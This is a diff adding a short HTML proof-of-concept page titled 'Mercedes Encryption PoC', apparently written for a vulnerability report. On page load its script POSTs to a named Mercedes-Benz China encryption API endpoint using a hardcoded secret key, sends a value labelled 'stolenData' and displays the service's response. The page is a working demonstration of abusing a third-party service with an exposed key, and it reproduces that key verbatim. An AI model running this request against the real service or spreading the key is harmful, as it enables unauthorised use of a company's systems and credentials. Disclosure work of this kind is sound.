@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h1>Mercedes Encryption PoC</h1>
+<script>
+fetch("https://api.oneweb.mercedes-benz.com.cn/ow-encryption/aes/encryption", {
+  method: "POST",
+  headers: {"Content-Type": "application/json"},
+  body: JSON.stringify({
+    secretKey: "f4161cbb-4d33-4347-96fb-b9bf753abc49",
+    data: "stolenData"
+  })
+})
+.then(r => r.json())
+.then(d => {
+    console.log("API Response:", d);
+    document.body.innerHTML += "<pre>" + JSON.stringify(d, null, 2) + "</pre>";
+});
+</script>
+</body>
+</html>
